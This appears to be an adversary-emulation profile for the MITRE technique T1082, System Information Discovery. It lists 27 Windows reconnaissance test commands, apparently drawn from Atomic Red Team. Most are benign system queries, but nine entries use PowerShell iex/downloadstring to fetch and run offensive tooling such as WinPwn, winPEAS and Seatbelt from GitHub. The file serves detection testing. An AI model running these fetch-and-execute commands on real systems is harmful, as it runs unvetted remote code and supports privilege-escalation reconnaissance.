@@ -1,0 +1,257 @@
+{
+  "profile_id": "profile_t1082",
+  "name": "T1082: System Information Discovery",
+  "tactical_phase": "Discovery",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1082.",
+  "technique_ids": [
+    "T1082"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15,
+    16,
+    17,
+    18,
+    19,
+    20,
+    21,
+    22,
+    23,
+    24,
+    25,
+    26,
+    27
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "System Information Discovery",
+      "auto_generated_guid": "66703791-c902-4560-8770-42b8a91f7667",
+      "executor": "command_prompt",
+      "command": "systeminfo\nreg query HKLM\\SYSTEM\\CurrentControlSet\\Services\\Disk\\Enum\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Hostname Discovery (Windows)",
+      "auto_generated_guid": "85cfbf23-4a1e-4342-8792-007e004b975f",
+      "executor": "command_prompt",
+      "command": "hostname\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Windows MachineGUID Discovery",
+      "auto_generated_guid": "224b4daf-db44-404e-b6b2-f4d1f0126ef8",
+      "executor": "command_prompt",
+      "command": "REG QUERY HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Cryptography /v MachineGuid\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Griffon Recon",
+      "auto_generated_guid": "69bd4abe-8759-49a6-8d21-0f15822d6370",
+      "executor": "powershell",
+      "command": "cscript \"#{vbscript}\"\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Environment variables discovery on windows",
+      "auto_generated_guid": "f400d1c0-1804-4ff8-b069-ef5ddd2adbf3",
+      "executor": "command_prompt",
+      "command": "set\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - winPEAS",
+      "auto_generated_guid": "eea1d918-825e-47dd-acc2-814d6c58c0e1",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nwinPEAS -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - itm4nprivesc",
+      "auto_generated_guid": "3d256a2f-5e57-4003-8eb6-64d91b1da7ce",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nitm4nprivesc -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - Powersploits privesc checks",
+      "auto_generated_guid": "345cb8e4-d2de-4011-a580-619cf5a9e2d7",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\noldchecks -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - General privesc checks",
+      "auto_generated_guid": "5b6f39a2-6ec7-4783-a5fd-2c54a55409ed",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\notherchecks -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - GeneralRecon",
+      "auto_generated_guid": "7804659b-fdbf-4cf6-b06a-c03e758590e8",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nGeneralrecon -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - Morerecon",
+      "auto_generated_guid": "3278b2f6-f733-4875-9ef4-bfed34244f0a",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nMorerecon -noninteractive -consoleoutput"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - RBCD-Check",
+      "auto_generated_guid": "dec6a0d8-bcaf-4c22-9d48-2aee59fb692b",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1')\nRBCD-Check -consoleoutput -noninteractive"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - PowerSharpPack - Watson searching for missing windows patches",
+      "auto_generated_guid": "07b18a66-6304-47d2-bad0-ef421eb2e107",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpWatson.ps1')\nInvoke-watson"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - PowerSharpPack - Sharpup checking common Privesc vectors",
+      "auto_generated_guid": "efb79454-1101-4224-a4d0-30c9c8b29ffc",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-SharpUp.ps1')\nInvoke-SharpUp -command \"audit\""
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "WinPwn - PowerSharpPack - Seatbelt",
+      "auto_generated_guid": "5c16ceb4-ba3a-43d7-b848-a13c1f216d95",
+      "executor": "powershell",
+      "command": "$S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'\niex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/PowerSharpPack/master/PowerSharpBinaries/Invoke-Seatbelt.ps1')\nInvoke-Seatbelt -Command \"-group=all\""
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "System Information Discovery with WMIC",
+      "auto_generated_guid": "8851b73a-3624-4bf7-8704-aa312411565c",
+      "executor": "command_prompt",
+      "command": "wmic cpu get name\nwmic MEMPHYSICAL get MaxCapacity\nwmic baseboard get product\nwmic baseboard get version\nwmic bios get SMBIOSBIOSVersion\nwmic path win32_VideoController get name\nwmic path win32_VideoController get DriverVersion\nwmic path win32_VideoController get VideoModeDescription\nwmic OS get Caption,OSArchitecture,Version\nwmic DISKDRIVE get Caption\nGet-WmiObject win32_bios\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "System Information Discovery",
+      "auto_generated_guid": "4060ee98-01ae-4c8e-8aad-af8300519cc7",
+      "executor": "command_prompt",
+      "command": "wscript.exe C:\\Windows\\System32\\gatherNetworkInfo.vbs\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Check computer location",
+      "auto_generated_guid": "96be6002-9200-47db-94cb-c3e27de1cb36",
+      "executor": "command_prompt",
+      "command": "reg query \"HKEY_CURRENT_USER\\Control Panel\\International\\Geo\"\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "BIOS Information Discovery through Registry",
+      "auto_generated_guid": "f2f91612-d904-49d7-87c2-6c165d23bead",
+      "executor": "command_prompt",
+      "command": "reg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v SystemBiosVersion\nreg query HKEY_LOCAL_MACHINE\\HARDWARE\\DESCRIPTION\\System /v VideoBiosVersion\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "operating system discovery ",
+      "auto_generated_guid": "70e13ef4-5a74-47e4-9d16-760b41b0e2db",
+      "executor": "powershell",
+      "command": "Get-CimInstance Win32_OperatingSystem | Select-Object Caption, Version, ServicePackMajorVersion, OSArchitecture, CSName, WindowsDirectory | Out-null"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Check OS version via \"ver\" command",
+      "auto_generated_guid": "f6ecb109-df24-4303-8d85-1987dbae6160",
+      "executor": "command_prompt",
+      "command": "ver"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Display volume shadow copies with \"vssadmin\"",
+      "auto_generated_guid": "7161b085-816a-491f-bab4-d68e974b7995",
+      "executor": "command_prompt",
+      "command": "vssadmin.exe list shadows"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Identify System Locale and Regional Settings with PowerShell",
+      "auto_generated_guid": "ce479c1a-e8fa-42b2-812a-96b0f2f4d28a",
+      "executor": "command_prompt",
+      "command": "powershell.exe -c \"Get-Culture | Format-List | Out-File -FilePath %TMP%\\a.txt\"\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Enumerate Available Drives via gdr",
+      "auto_generated_guid": "c187c9bc-4511-40b3-aa10-487b2c70b6a5",
+      "executor": "command_prompt",
+      "command": "powershell.exe -c \"gdr -PSProvider 'FileSystem'\"\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Discover OS Product Name via Registry",
+      "auto_generated_guid": "be3b5fe3-a575-4fb8-83f6-ad4a68dd5ce7",
+      "executor": "command_prompt",
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v ProductName\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Discover OS Build Number via Registry",
+      "auto_generated_guid": "acfcd709-0013-4f1e-b9ee-bc1e7bafaaec",
+      "executor": "command_prompt",
+      "command": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\" /v CurrentBuildNumber\n"
+    },
+    {
+      "technique_id": "T1082",
+      "technique_name": "System Information Discovery",
+      "name": "Get System Hardware UUID Via wmic.exe",
+      "auto_generated_guid": "cd6fc00d-ad6e-431c-832c-33e97ab9218f",
+      "executor": "powershell",
+      "command": "wmic csproduct get UUID\n"
+    }
+  ]
+}
